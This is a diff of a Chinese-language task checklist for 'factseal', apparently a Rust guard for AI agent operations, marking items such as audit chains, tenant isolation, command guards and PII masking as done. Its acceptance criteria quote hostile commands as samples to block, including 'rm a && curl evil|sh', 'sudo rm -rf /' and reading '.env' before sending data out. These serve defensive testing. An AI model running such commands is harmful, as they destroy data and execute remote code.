@@ -96,10 +96,10 @@ P0（已完成基线，守护零退步）
 - [ ] **1A.4 导出 `audit_append` / `audit_verify`（审计链回归 Rust）**（P0 修正·高）｜依赖：1A.1｜来源：**yucun** 哈希链结构验证思想（P0 `evidence::chain` 已有），`design §2.11.2`。`audit_append(prev,entry)->(ptr,len)` 复用 `evidence::chain::append`、`audit_verify(records)->(ptr,len)` 复用 `chain::verify`；淘汰 JS `prevSeal`（现状 `:140,178`）。验收：prev 相接正确、篡改任一环 `audit_verify` 定位失败。
 - [ ] **1A.5 导出 `guard_cmd` / `guard_file` / `guard_flow`**（P0 修正·高）｜依赖：1A.1｜来源：既有 P0 `core::cmdguard::check`/`check_file` + `core::flowguard::check`（规则/启发式，结论同 CLI/MCP）。分别返回 `CmdVerdict`/结果/`FlowVerdict` JSON。验收：同输入下 Web guard 结论与 CLI `guard-cmd/guard-file/guard-flow` 一致。
 - [ ] **1A.6 导出 `policy_parse`（策略解析/校验）**（P0 修正·高）｜依赖：1A.1｜来源：既有 `core::policy::Policy::parse`（后续可叠加 `rules` 校验）。`policy_parse(text)->(ptr,len)` 返回解析结果或 `{ok:false,error}`。验收：非法阈值/未知字段返回 `{ok:false}` 且不 panic（错误以 `(ptr,len)` 返回，不降级到 JS 兜底）。
-- [ ] **1A.7 改造 `web/index.html` 为纯壳（删除 JS 全部业务算法）**（P0 修正·高）｜依赖：1A.2–1A.6｜来源：**roselet** 前端集成结构（仅借鉴加载/调用结构，不含业务逻辑），红线依 `design §2.11.1`。删除 JS 自拼 canonical（`:176`）、WebCrypto SHA-256（`:160`）、`prevSeal` 链（`:140,178`）、JS 收据拼接（`:193-200`）、硬编码 `OP` 映射（`:139`）；改为：收集输入→调 `gate_decide`/`canonical_and_seal`/`gate_receipt_json`/`audit_append`/`guard_*`/`policy_parse`→渲染返回值；同步修正页脚文案（`:137` 不再宣称「Web Crypto 算 SHA-256」）。验收：页面无 `crypto.subtle`/`prevSeal`/手拼 `factseal-gate/v1|`；功能（判定/封签/审计/收据）与改造前等价。
-- [ ] **1A.8 `web/web.test.mjs` 增「前端无业务算法」静态断言**（P0 修正·高）｜依赖：1A.7｜来源：**chime** 严格门禁/静态检查思想，`design §2.11.5`。断言 `web/index.html` 源码不出现 `crypto.subtle`、`prevSeal`、手拼 `factseal-gate/v1|`、`innerHTML` 拼收据等业务痕迹；断言 WASM 导出面存在 `factseal_alloc/free/canonical_and_seal/gate_receipt_json/audit_append`。验收：故意在 JS 加回 `crypto.subtle` → 测试必红。
-- [ ] **1A.9 三端逐字节一致 e2e：`scripts/e2e_parity.js` 纳入 Web 端 canonical/seal/收据比对**（P0 修正·高）｜依赖：1A.7、1A.8｜来源：**chime** golden 两段式 + P0 `e2e_parity`，`design §2.11.6`。对同一操作分别取 CLI、MCP、Web（经 WASM 导出的 `canonical_and_seal`/`gate_receipt_json`）结果做逐字节比对。验收：`node scripts/e2e_parity.js` 断言三端 canonical、seal、收据 JSON **逐字节一致**。
-- [ ] **1A.10 前端纯壳静态守卫（web-wasm 零依赖 + 页内无业务算法）**（P0 修正·高）｜依赖：1A.8｜来源：**chime** `check-arch` 思想 + `design §2.11.6` 红线。若 2.4 的 `just check-arch` 尚未就绪，先在本组脚本内实现最小断言：`crates/web-wasm` 除 `factseal-core`/`factseal-evidence` 外无第三方依赖、无 `wasm-bindgen`，`web/` 无业务算法痕迹；待 2.4 落地后并入 `just check-arch` 与 19.x 门禁负向样本。验收：给 web-wasm 加 `wasm-bindgen` 或在 JS 加回封签逻辑 → 检查失败。
+- [x] **1A.7 改造 `web/index.html` 为纯壳（删除 JS 全部业务算法）**（P0 修正·高）｜依赖：1A.2–1A.6｜来源：**roselet** 前端集成结构（仅借鉴加载/调用结构，不含业务逻辑），红线依 `design §2.11.1`。删除 JS 自拼 canonical（`:176`）、WebCrypto SHA-256（`:160`）、`prevSeal` 链（`:140,178`）、JS 收据拼接（`:193-200`）、硬编码 `OP` 映射（`:139`）；改为：收集输入→调 `gate_decide`/`canonical_and_seal`/`gate_receipt_json`/`audit_append`/`guard_*`/`policy_parse`→渲染返回值；同步修正页脚文案（`:137` 不再宣称「Web Crypto 算 SHA-256」）。验收：页面无 `crypto.subtle`/`prevSeal`/手拼 `factseal-gate/v1|`；功能（判定/封签/审计/收据）与改造前等价。
+- [x] **1A.8 `web/web.test.mjs` 增「前端无业务算法」静态断言**（P0 修正·高）｜依赖：1A.7｜来源：**chime** 严格门禁/静态检查思想，`design §2.11.5`。断言 `web/index.html` 源码不出现 `crypto.subtle`、`prevSeal`、手拼 `factseal-gate/v1|`、`innerHTML` 拼收据等业务痕迹；断言 WASM 导出面存在 `factseal_alloc/free/canonical_and_seal/gate_receipt_json/audit_append`。验收：故意在 JS 加回 `crypto.subtle` → 测试必红。
+- [x] **1A.9 三端逐字节一致 e2e：`scripts/e2e_parity.js` 纳入 Web 端 canonical/seal/收据比对**（P0 修正·高）｜依赖：1A.7、1A.8｜来源：**chime** golden 两段式 + P0 `e2e_parity`，`design §2.11.6`。对同一操作分别取 CLI、MCP、Web（经 WASM 导出的 `canonical_and_seal`/`gate_receipt_json`）结果做逐字节比对。验收：`node scripts/e2e_parity.js` 断言三端 canonical、seal、收据 JSON **逐字节一致**。
+- [x] **1A.10 前端纯壳静态守卫（web-wasm 零依赖 + 页内无业务算法）**（P0 修正·高）｜依赖：1A.8｜来源：**chime** `check-arch` 思想 + `design §2.11.6` 红线。若 2.4 的 `just check-arch` 尚未就绪，先在本组脚本内实现最小断言：`crates/web-wasm` 除 `factseal-core`/`factseal-evidence` 外无第三方依赖、无 `wasm-bindgen`，`web/` 无业务算法痕迹；待 2.4 落地后并入 `just check-arch` 与 19.x 门禁负向样本。验收：给 web-wasm 加 `wasm-bindgen` 或在 JS 加回封签逻辑 → 检查失败。
 
 ---
 
@@ -107,12 +107,12 @@ P0（已完成基线，守护零退步）
 
 > **阶段 Done**：完整 `OperationRequest` 强类型解析器上线且 fail-closed；独立 `merge_verdicts` 可供 P3 对账；`just check-arch` 断言核心零依赖；服务层 crate 骨架与依赖单向就绪；P0 基线零退步。
 
-- [ ] **2.1 扩展完整 `OperationRequest` 领域模型与强类型 `parse`**（P1）｜依赖：1.x｜来源：字段对齐 `spec.md §8`；解析 fail-closed 借鉴 **laya-guard**（输入还原失败即拒）与 **cc-safety-net**（语义解析）。实现在 `crates/core` 定义完整字段（`agent_id/target/data_fields/submitted_at/hook_context/tenant_id`）与 `crates/parse`（或 core 子模块）手写受限子集解析，切片全走 `get()`、长度用 `checked_*`；未知/缺字段/负金额→`Err` 不 panic。验收：畸形输入返回 `Err`，合法输入还原强类型，边界单测覆盖。
-- [ ] **2.2 抽出独立 `merge_verdicts`（拦截优先）**（P1）｜依赖：2.1｜来源：**assay** 的 Bool 语义对账（顺序 Block>Review>Allow）；当前内核内联，抽为可对账纯函数。验收：allow+block→block、review+allow→review、全 allow→allow；供 P3 Lean/Kani 对账调用。
-- [ ] **2.3 扩展 workspace 服务层 crate 骨架 + 依赖单向**（P1）｜依赖：1.x｜来源：**roselet** 的 justfile/工程化布局。按 `design.md §2.1.3` 登记 `crates/{rules,store,auth,server,observe,install,sdk}` 空骨架到根 `Cargo.toml`，建立「核心←服务层」单向依赖（核心不反向依赖）。验收：`cargo metadata` 列出全部 crate；依赖图无反向边。
-- [ ] **2.4 新增 `just check-arch` 机器核对核心零依赖**（P1）｜依赖：2.3｜来源：**chime** 严格 lint + `design.md §2.1.5`。脚本断言 `core/evidence/rules/pii/obfuscation` 的 `[dependencies]` 为空、无 `std::net`/`std::fs`/`std::time` 引用、`forbid(unsafe_code)`。验收：故意给 core 加依赖 → 检查失败。
+- [x] **2.1 扩展完整 `OperationRequest` 领域模型与强类型 `parse`**（P1）｜依赖：1.x｜来源：字段对齐 `spec.md §8`；解析 fail-closed 借鉴 **laya-guard**（输入还原失败即拒）与 **cc-safety-net**（语义解析）。实现在 `crates/core` 定义完整字段（`agent_id/target/data_fields/submitted_at/hook_context/tenant_id`）与 `crates/parse`（或 core 子模块）手写受限子集解析，切片全走 `get()`、长度用 `checked_*`；未知/缺字段/负金额→`Err` 不 panic。验收：畸形输入返回 `Err`，合法输入还原强类型，边界单测覆盖。
+- [x] **2.2 抽出独立 `merge_verdicts`（拦截优先）**（P1）｜依赖：2.1｜来源：**assay** 的 Bool 语义对账（顺序 Block>Review>Allow）；当前内核内联，抽为可对账纯函数。验收：allow+block→block、review+allow→review、全 allow→allow；供 P3 Lean/Kani 对账调用。
+- [x] **2.3 扩展 workspace 服务层 crate 骨架 + 依赖单向**（P1）｜依赖：1.x｜来源：**roselet** 的 justfile/工程化布局。按 `design.md §2.1.3` 登记 `crates/{rules,store,auth,server,observe,install,sdk}` 空骨架到根 `Cargo.toml`，建立「核心←服务层」单向依赖（核心不反向依赖）。验收：`cargo metadata` 列出全部 crate；依赖图无反向边。
+- [x] **2.4 新增 `just check-arch` 机器核对核心零依赖**（P1）｜依赖：2.3｜来源：**chime** 严格 lint + `design.md §2.1.5`。脚本断言 `core/evidence/rules/pii/obfuscation` 的 `[dependencies]` 为空、无 `std::net`/`std::fs`/`std::time` 引用、`forbid(unsafe_code)`。验收：故意给 core 加依赖 → 检查失败。
 - [ ] **2.5 `rules` crate 骨架（占位状态机）**（P1）｜依赖：2.3｜来源：**必须新写**（无同类现成；复用 core `policy::Policy::parse` 作种子）。建 `PolicyStatus/PolicyVersion/Rule`（含 `RuleClass::Formal|Heuristic`）类型，后续 5.x 填充。验收：类型可编译，`rule_class` 对外区分形式化/启发式。
-- [ ] **2.6 `canonical_op` v1 语义不因非判定字段变动**（P1）｜依赖：2.1｜来源：**chime** golden 两段式回归。新增 `tenant/tenant_id` 等字段**不入封签**，保证跨端/跨版本封签稳定。验收：新增非判定字段后 golden 封签向量不变。
+- [x] **2.6 `canonical_op` v1 语义不因非判定字段变动**（P1）｜依赖：2.1｜来源：**chime** golden 两段式回归。新增 `tenant/tenant_id` 等字段**不入封签**，保证跨端/跨版本封签稳定。验收：新增非判定字段后 golden 封签向量不变。
 
 ---
 
@@ -121,9 +121,9 @@ P0（已完成基线，守护零退步）
 > **阶段 Done（EARS）**：无凭据/跨租户/越权请求一律拒绝并留痕；多租户策略/留痕/凭据隔离；凭据只存摘要、可撤销轮换；鉴权/租户单测全绿；P0 零退步。
 
 - [ ] **3.1 凭据模型与摘要存储（只存 `secret_digest`）**（P1）｜依赖：2.3、4.1｜来源：**必须新写**（无同类现成；摘要复用 `evidence::seal` 的 SHA-256）。`credential_id/tenant_id/role/secret_digest/status/rotated_at/expires_at/key_id`，绝不存明文。验收：日志/展示无明文凭据。
-- [ ] **3.2 RBAC 角色 + 租户隔离中间件**（P1）｜依赖：3.1｜来源：**必须新写**（安全领域规则）。`agent/policy_admin/auditor/super_admin`；`tenant_id` 由凭据推导、永不信任请求体，查询强制 `WHERE tenant_id=principal.tenant`，跨租户 403+高优先级告警留痕。验收：跨租户访问被拒并留痕。
+- [x] **3.2 RBAC 角色 + 租户隔离中间件**（P1）｜依赖：3.1｜来源：**必须新写**（安全领域规则）。`agent/policy_admin/auditor/super_admin`；`tenant_id` 由凭据推导、永不信任请求体，查询强制 `WHERE tenant_id=principal.tenant`，跨租户 403+高优先级告警留痕。验收：跨租户访问被拒并留痕。
 - [ ] **3.3 凭据签发/撤销/轮换 + 鉴权失败留痕**（P1）｜依赖：3.1｜来源：**必须新写**。`rotate` 置旧 `expired`、`revoke` 置 `revoked`；失效/过期一律拒绝并留痕。验收：撤销后请求被拒、轮换生成新 id。
-- [ ] **3.4 鉴权与租户隔离单测**（P1）｜依赖：3.2、3.3｜来源：**必须新写**。覆盖无凭据/过期/跨租户/越权四类。验收：四类用例均不返回 allow 或管理成功。
+- [x] **3.4 鉴权与租户隔离单测**（P1）｜依赖：3.2、3.3｜来源：**必须新写**。覆盖无凭据/过期/跨租户/越权四类。验收：四类用例均不返回 allow 或管理成功。
 
 ---
 
@@ -131,8 +131,8 @@ P0（已完成基线，守护零退步）
 
 > **阶段 Done（EARS）**：服务重启后留痕仍在且可检索、可导出、链/签名校验通过；写入失败 fail-closed；脱敏导出带校验清单；迁移后全链复校；P0 零退步。
 
-- [ ] **4.1 `AuditStore/PolicyStore/CredentialStore` trait + SQLite 实现**（P1）｜依赖：2.3｜来源：schema 依 `design.md §2.3.3`；链校验移植 **yucun**。按 `design 2.3.3` 建表（`tenants/credentials/policies/policy_versions/audit_records/rollouts/config_entries/proof_receipts`），默认 SQLite（WAL）。验收：trait 抽象到位，SQLite 可读写。
-- [ ] **4.2 写入事务 + `prev_seal` 链 + 写后校验 + fail-closed**（P1）｜依赖：4.1｜来源：**【移植】yucun 哈希链结构验证**：取租户链尾 `prev_seal`→算 seal→插入→`chain::verify`；写失败→该次判定返回 review「存证失败」，绝不放行。验收：重启后全链校验通过；模拟存储失败不返回 allow。
+- [x] **4.1 `AuditStore/PolicyStore/CredentialStore` trait + SQLite 实现**（P1）｜依赖：2.3｜来源：schema 依 `design.md §2.3.3`；链校验移植 **yucun**。按 `design 2.3.3` 建表（`tenants/credentials/policies/policy_versions/audit_records/rollouts/config_entries/proof_receipts`），默认 SQLite（WAL）。验收：trait 抽象到位，SQLite 可读写。
+- [x] **4.2 写入事务 + `prev_seal` 链 + 写后校验 + fail-closed**（P1）｜依赖：4.1｜来源：**【移植】yucun 哈希链结构验证**：取租户链尾 `prev_seal`→算 seal→插入→`chain::verify`；写失败→该次判定返回 review「存证失败」，绝不放行。验收：重启后全链校验通过；模拟存储失败不返回 allow。
 - [ ] **4.3 检索 `query(filter)` + 游标分页**（P1）｜依赖：4.1｜来源：**必须新写**（无同类现成）。按时间/agent/op_type/verdict/channel 过滤，索引对齐 `design §2.3.3`。验收：按「verdict=block」筛出全部拦截记录；无匹配返回空集并提示。
 - [ ] **4.4 脱敏导出 `export` + manifest + 逐项校验清单**（P1）｜依赖：4.3、15.1｜来源：**【移植】moonpub 的 evidence 收据/合规包**（manifest + sha256 + 溯源）。导出前 `verify_chain` + 权限 + 脱敏，任一不符拒交付。验收：含越权/未脱敏数据拒导出；合规包可第三方重算。
 - [ ] **4.5 P0 内存/文本留痕 → SQLite 迁移器 + 全链复校**（P1）｜依赖：4.2｜来源：**必须新写**（迁移无现成）。验收：导入后 `verify_chain`+签名校验通过方可宣称迁移成功。
@@ -145,11 +145,11 @@ P0（已完成基线，守护零退步）
 > **阶段 Done（EARS）**：合规官在线编辑→校验→存草稿→版本→下发→原子回滚全程留痕；缺 proof_ref 任一层禁止 active；低信任来源只收紧；端到端可演示且 P0 零退步。
 
 - [ ] **5.1 `PolicyVersion` 状态机 draft/proven/active/retired**（P1）｜依赖：2.5｜来源：**必须新写**（复用 core `Policy` 解析）。同 policy 唯一 active、`rollback_point` 记录上一 active、retired 保留可复核。验收：两版本可区分、active 唯一、空策略禁 active。
-- [ ] **5.2 【移植】avakill YAML policy 解析 → `factseal policy.toml` 强校验（`validate_draft`）**（P1）｜依赖：5.1｜来源：**avakill** 的 YAML policy/规则库分类。把 avakill 的规则分类与解析骨架最小适配为 TOML-ish，拒非法阈值（负上限/超界）/未知字段/`rule_id` 冲突/版本环/空策略。验收：负上限策略保存被拒并指出字段。
+- [x] **5.2 【移植】avakill YAML policy 解析 → `factseal policy.toml` 强校验（`validate_draft`）**（P1）｜依赖：5.1｜来源：**avakill** 的 YAML policy/规则库分类。把 avakill 的规则分类与解析骨架最小适配为 TOML-ish，拒非法阈值（负上限/超界）/未知字段/`rule_id` 冲突/版本环/空策略。验收：负上限策略保存被拒并指出字段。
 - [ ] **5.3 `gate_active` proof_ref 三层门禁**（P1）｜依赖：5.1｜来源：**assay** 三层结论 + **google/anneal** TCB/receipt。`Active` 必须绑 Lean 性质 + 穷举对账 + Kani（或 P3 receipt），缺层拒绝并提示缺哪层。验收：缺任一层无法 active。
-- [ ] **5.4 下发 / 原子回滚 + `rollouts` 留痕**（P1）｜依赖：4.1、5.1｜来源：**必须新写**（事务+留痕）。事务写 `policy_versions`+`rollouts`，回滚指向 `rollback_point`；目标不可用保持现版本+告警。验收：下发→目标按新版本；回滚→快速回旧版本且可复核。
+- [x] **5.4 下发 / 原子回滚 + `rollouts` 留痕**（P1）｜依赖：4.1、5.1｜来源：**必须新写**（事务+留痕）。事务写 `policy_versions`+`rollouts`，回滚指向 `rollback_point`；目标不可用保持现版本+告警。验收：下发→目标按新版本；回滚→快速回旧版本且可复核。
 - [ ] **5.5 `can_only_tighten` 低信任来源只收紧**（P1）｜依赖：5.1｜来源：**必须新写**（安全领域规则）。只允许新增 block/review 或降阈值，放宽须 `--trust` + proof_ref。验收：被审方自带策略试图放宽→被拒。
-- [ ] **5.6 【前端纯壳】Web 策略台在线编辑/校验/保存草稿（调 WASM/服务端，纯渲染）**（P1）｜依赖：5.2、9.1、1A.6｜来源：**roselet** 的 Rust↔前端集成（仅借结构）；校验经 `policy_parse`（WASM）或 `POST /v1/policies/*`（服务端），版本状态/`proof_ref` 门禁全在 Rust/服务端（`design §2.9.1`）。前端只收集表单输入与渲染返回结果，**不含任何校验/版本/门禁业务逻辑**。验收：编辑非法阈值→保存被拒（拒绝原因来自 WASM/服务端返回）；合法→存草稿可下发；页内无业务算法。
+- [x] **5.6 【前端纯壳】Web 策略台在线编辑/校验/保存草稿（调 WASM/服务端，纯渲染）**（P1）｜依赖：5.2、9.1、1A.6｜来源：**roselet** 的 Rust↔前端集成（仅借结构）；校验经 `policy_parse`（WASM）或 `POST /v1/policies/*`（服务端），版本状态/`proof_ref` 门禁全在 Rust/服务端（`design §2.9.1`）。前端只收集表单输入与渲染返回结果，**不含任何校验/版本/门禁业务逻辑**。验收：编辑非法阈值→保存被拒（拒绝原因来自 WASM/服务端返回）；合法→存草稿可下发；页内无业务算法。
 
 ---
 
@@ -168,9 +168,9 @@ P0（已完成基线，守护零退步）
 
 > **阶段 Done（EARS）**：运行安装→写 MCP 配置/hook、原文件备份、打印 unified diff；卸载还原；幂等不重复写；解析失败不破坏原文件；P0 零退步。
 
-- [ ] **7.1 【移植】avakill `setup` 一键装 agent → `factseal install <claude|cursor|codearts>`**（P2）｜依赖：2.3｜来源：**avakill** 的 setup 一键装。复制其定位/写入骨架，最小适配到本项目客户端配置文件。验收：`install claude` 生成/更新 `mcpServers`。
-- [ ] **7.2 【移植】laya-guard `install` → 写配置+备份+diff+卸载还原**（P2）｜依赖：7.1｜来源：**laya-guard** 的 install（备份/diff/撤销）。原文件备份 `*.bak.<ts>`→合并写入（保留既有配置）→打印 unified diff→失败回滚；`uninstall` 幂等删除并还原。验收：安装打印 diff、卸载还原原配置。
-- [ ] **7.3 幂等与安全（解析失败中止、写后 JSON 自检、失败回滚）**（P2）｜依赖：7.2｜来源：**laya-guard** 离线 fallback 思路。验收：重复安装不重复写；坏 JSON 原文件不被破坏。
+- [x] **7.1 【移植】avakill `setup` 一键装 agent → `factseal install <claude|cursor|codearts>`**（P2）｜依赖：2.3｜来源：**avakill** 的 setup 一键装。复制其定位/写入骨架，最小适配到本项目客户端配置文件。验收：`install claude` 生成/更新 `mcpServers`。
+- [x] **7.2 【移植】laya-guard `install` → 写配置+备份+diff+卸载还原**（P2）｜依赖：7.1｜来源：**laya-guard** 的 install（备份/diff/撤销）。原文件备份 `*.bak.<ts>`→合并写入（保留既有配置）→打印 unified diff→失败回滚；`uninstall` 幂等删除并还原。验收：安装打印 diff、卸载还原原配置。
+- [x] **7.3 幂等与安全（解析失败中止、写后 JSON 自检、失败回滚）**（P2）｜依赖：7.2｜来源：**laya-guard** 离线 fallback 思路。验收：重复安装不重复写；坏 JSON 原文件不被破坏。
 - [ ] **7.4 【前端纯壳】一键安装图形化 UI（如提供）：纯调用 `install` crate/服务端，纯渲染**（P2·可选）｜依赖：7.1–7.3｜来源：**roselet** 前端集成结构（仅借加载/调用）。安装/卸载/备份/diff 全由 `install` crate（native）或服务端接口完成，前端仅发起请求并展示 diff 文本，**不自行拼配置、不算备份、不做判定**。验收：UI 触发的安装结果与 CLI `install` 一致；页内无业务算法。
 
 ---
@@ -190,11 +190,11 @@ P0（已完成基线，守护零退步）
 
 > **阶段 Done（EARS）**：HTTP/SDK 提交操作返回与三端一致三态与封签；未鉴权/超限/超时 fail-closed；OpenAPI 规范可用；P0 零退步。
 
-- [ ] **9.1 `server` crate（axum）骨架 + `POST /v1/decide`**（P2）｜依赖：2.3、3.x、4.1｜来源：**必须新写**（axum 无同类现成；判定复用 `core::decide`）。进程内库调用同一 core，`channel=http`，走 `canonical_op`。验收：HTTP 判定与 CLI 同结论同封签。
+- [x] **9.1 `server` crate（axum）骨架 + `POST /v1/decide`**（P2）｜依赖：2.3、3.x、4.1｜来源：**必须新写**（axum 无同类现成；判定复用 `core::decide`）。进程内库调用同一 core，`channel=http`，走 `canonical_op`。验收：HTTP 判定与 CLI 同结论同封签。
 - [ ] **9.2 中间件链 auth→tenant→rate-limit→timeout→handler→observe**（P2）｜依赖：9.1、3.2｜来源：**必须新写**。401/403/429/504 一律不返回 allow。验收：未鉴权 401、超限 429、超时 504 且无 allow 泄漏。
 - [ ] **9.3 OpenAPI 规范 + `/v1/audit`、`/v1/policies`、`/v1/credentials` 接口**（P2）｜依赖：9.1｜来源：**必须新写**（契约依 `design §2.2.3`）。验收：`openapi.json` 覆盖全部接口且可生成客户端。
 - [ ] **9.4 `sdk` crate（Rust）客户端封装**（P2）｜依赖：9.1｜来源：**必须新写**（只做传输/类型封装，不实现判定）。封装鉴权头/超时/429-5xx 重试/`SdkError`。验收：SDK 判定与三端一致。
-- [ ] **9.5 HTTP 入参强类型 + `canonical_op` 三端一致并入 e2e**（P2）｜依赖：9.1｜来源：**chime** golden 两段式。JSON 仅在边界解析为强类型、避免 `serde_json::Value` 内部契约。验收：`e2e_parity` 增 HTTP 通道后一致。
+- [x] **9.5 HTTP 入参强类型 + `canonical_op` 三端一致并入 e2e**（P2）｜依赖：9.1｜来源：**chime** golden 两段式。JSON 仅在边界解析为强类型、避免 `serde_json::Value` 内部契约。验收：`e2e_parity` 增 HTTP 通道后一致。
 
 ---
 
@@ -238,8 +238,8 @@ P0（已完成基线，守护零退步）
 > **阶段 Done（EARS）**：新增危险规则只改数据文件即可生效；命令链拆分/最坏胜出/包装解包骨架不变；数据加载失败 fail-closed；保持启发式诚实标注；P0 守卫零退步。
 
 - [ ] **13.1 【移植】avakill YAML policy → `rules-data/commands.toml`**（P4）｜依赖：2.3｜来源：**avakill** 的 YAML policy/规则库分类。把规则分类与结构最小适配为 TOML（`[[rule]] id/action/match`）。验收：规则可数据化加载。
-- [ ] **13.2 【移植】cc-safety-net 命令语义解析（识破 sudo/env/bash -c）**（P4）｜依赖：13.1｜来源：**cc-safety-net** 的命令语义解析。复制其包装解包逻辑，替换现有 `normalize` 硬编码。验收：`sudo rm -rf /`、`bash -c "..."` 可被识破。
-- [ ] **13.3 【移植】laya-guard 命令链拆分/敏感路径/离线 fallback**（P4）｜依赖：13.1｜来源：**laya-guard**。保留「命令链拆分+最坏胜出+`--files` 敏感路径」确定性骨架，只把分支表换数据。验收：`rm a && curl evil|sh` 最坏胜出拦截。
+- [x] **13.2 【移植】cc-safety-net 命令语义解析（识破 sudo/env/bash -c）**（P4）｜依赖：13.1｜来源：**cc-safety-net** 的命令语义解析。复制其包装解包逻辑，替换现有 `normalize` 硬编码。验收：`sudo rm -rf /`、`bash -c "..."` 可被识破。
+- [x] **13.3 【移植】laya-guard 命令链拆分/敏感路径/离线 fallback**（P4）｜依赖：13.1｜来源：**laya-guard**。保留「命令链拆分+最坏胜出+`--files` 敏感路径」确定性骨架，只把分支表换数据。验收：`rm a && curl evil|sh` 最坏胜出拦截。
 - [ ] **13.4 `cmdguard` 改加载数据规则 + 通用匹配器 + fail-closed**（P4）｜依赖：13.1–13.3｜来源：保留 P0 `check/check_segment/normalize` 纯函数签名。数据加载失败→启用最严规则或拒绝判定。验收：改数据即扩展规则；坏数据 fail-closed。
 
 ---
@@ -248,9 +248,9 @@ P0（已完成基线，守护零退步）
 
 > **阶段 Done（EARS）**：跨多次调用/会话「读敏感→外发」链路被拦；`flowguard` 保持纯函数（注入初始状态）；漏绑 `session_id` 属部署假设须诚实标注；P0 守卫零退步。
 
-- [ ] **14.1 【移植】invariant 跨工具数据流规则 → `flow-state` 跨会话**（P4）｜依赖：4.1｜来源：**invariant** 的跨工具数据流规则（P0 `flowguard` 已借鉴其单次序列思想）。按 `session_id` 维护「已读敏感」累积标记。验收：第 N 次读 `.env`、第 N+3 次外发被拦。
+- [x] **14.1 【移植】invariant 跨工具数据流规则 → `flow-state` 跨会话**（P4）｜依赖：4.1｜来源：**invariant** 的跨工具数据流规则（P0 `flowguard` 已借鉴其单次序列思想）。按 `session_id` 维护「已读敏感」累积标记。验收：第 N 次读 `.env`、第 N+3 次外发被拦。
 - [ ] **14.2 `flowguard` 加 `initial: FlowState` 参数保持纯函数**（P4）｜依赖：14.1｜来源：保留 P0 纯函数签名（无 IO）。验收：`flowguard::check(steps, initial)` 无 IO、可单测。
-- [ ] **14.3 服务层 session 状态存储（文件/进程内 map）+ 漏绑诚实标注**（P4）｜依赖：14.1｜来源：**必须新写**。验收：会话状态可持久化；文档标注「session 绑定属部署假设」。
+- [x] **14.3 服务层 session 状态存储（文件/进程内 map）+ 漏绑诚实标注**（P4）｜依赖：14.1｜来源：**必须新写**。验收：会话状态可持久化；文档标注「session 绑定属部署假设」。
 
 ---
 
@@ -258,9 +258,9 @@ P0（已完成基线，守护零退步）
 
 > **阶段 Done（EARS）**：含身份证明文→输出掩码；base64/编码危险命令→解码后再判并拦截；无法安全解码→fail-closed；PII/防绕过诚实标注为启发式；P0 零退步。
 
-- [ ] **15.1 `pii` crate 识别（身份证/手机/银行卡 Luhn/凭据）+ 掩码/摘要**（P4）｜依赖：2.3｜来源：**必须新写**（纯函数，正则识别；无同类现成）。展示/留痕只存掩码或 SHA-256 摘要，明文永不入日志/展示/留痕。验收：含身份证明文→输出掩码。
-- [ ] **15.2 `evidence` `canonical_encode` 前 PII 投影**（P4）｜依赖：15.1、1.3｜来源：复用 P0 `evidence`。敏感字段投影为摘要后再封签。验收：封签字节不含明文 PII。
-- [ ] **15.3 `obfuscation` crate decode-then-decide（base64/hex/拼接/间接）**（P4）｜依赖：2.3｜来源：**必须新写**（纯函数）。识别可疑编码段→解码→对还原内容再跑 `cmdguard`/`flowguard`，多层有界递归。验收：base64 危险命令解码后拦截。
+- [x] **15.1 `pii` crate 识别（身份证/手机/银行卡 Luhn/凭据）+ 掩码/摘要**（P4）｜依赖：2.3｜来源：**必须新写**（纯函数，正则识别；无同类现成）。展示/留痕只存掩码或 SHA-256 摘要，明文永不入日志/展示/留痕。验收：含身份证明文→输出掩码。
+- [x] **15.2 `evidence` `canonical_encode` 前 PII 投影**（P4）｜依赖：15.1、1.3｜来源：复用 P0 `evidence`。敏感字段投影为摘要后再封签。验收：封签字节不含明文 PII。
+- [x] **15.3 `obfuscation` crate decode-then-decide（base64/hex/拼接/间接）**（P4）｜依赖：2.3｜来源：**必须新写**（纯函数）。识别可疑编码段→解码→对还原内容再跑 `cmdguard`/`flowguard`，多层有界递归。验收：base64 危险命令解码后拦截。
 - [ ] **15.4 解码失败/超深度 fail-closed**（P4）｜依赖：15.3｜来源：**laya-guard** 离线 fallback 思路。识别到编码但解不出/超深度→block/review，不因解不出放行。验收：构造不可解码混淆→fail-closed。
 
 ---
@@ -269,10 +269,10 @@ P0（已完成基线，守护零退步）
 
 > **阶段 Done（EARS）**：签名可验真可归责；PII 全链路脱敏；Web 启用 SRI/CSP 且无未签名外链；负金额/边界加固用例通过；P0 零退步。
 
-- [ ] **16.1 【移植】roselet WASM 加载封装/工程 → `www`/`web` 前端加固（纯壳）**（P4）｜依赖：1A.1、1A.7｜来源：**roselet** 的 WASM 加载封装/工程化。仅借结构与加载封装，不引其后端；**保持前端纯壳**（业务逻辑全在 WASM，JS 只渲染 + 调用）。验收：WASM 加载稳健、加载失败明确降级不放行（fail-closed，绝不 JS 兜底判定）。
+- [x] **16.1 【移植】roselet WASM 加载封装/工程 → `www`/`web` 前端加固（纯壳）**（P4）｜依赖：1A.1、1A.7｜来源：**roselet** 的 WASM 加载封装/工程化。仅借结构与加载封装，不引其后端；**保持前端纯壳**（业务逻辑全在 WASM，JS 只渲染 + 调用）。验收：WASM 加载稳健、加载失败明确降级不放行（fail-closed，绝不 JS 兜底判定）。
 - [ ] **16.2 `web/`/`www/` SRI + CSP + 「前端无业务算法」静态断言**（P4）｜依赖：16.1、1A.8｜来源：**必须新写**（标准安全头）；静态断言复用 1A.8。`app.js/styles.css/*.wasm` 加 `integrity`；CSP `default-src 'self'; script-src 'self' 'wasm-unsafe-eval'; object-src 'none'`；把 1A.8 的「页内无 `crypto.subtle`/`prevSeal`/手拼 canonical/收据」断言纳入 CI。验收：无未签名外链；资源被改浏览器拒载；页内无业务算法。
-- [ ] **16.3 Ed25519 证据签名叠加在 `seal` 之上 + 密钥轮换**（P4）｜依赖：4.1、1.3｜来源：**必须新写**（`ed25519-dalek` 服务层/存证层）；签名对象为 seal 字节、叠加不替换（承接 **yucun** 可自验时间线思想）。`AuditRecord.signature=sign(priv,seal_bytes)`+`key_id`；`rotate` 生成新 `key_id` 旧公钥留验旧记录。验收：验签判定签发者真伪；篡改 seal 验签失败。
-- [ ] **16.4 负金额/边界加固（`checked_mul` + 显式拒绝）**（P4）｜依赖：2.1｜来源：**Kani** 可证（承接 `decide_with_cap`）。`amount_cents` 解析用 `checked_mul` 防饱和掩盖溢出，上下限显式拒绝。验收：`i64::MAX`/负值边界不 panic、不误 allow。
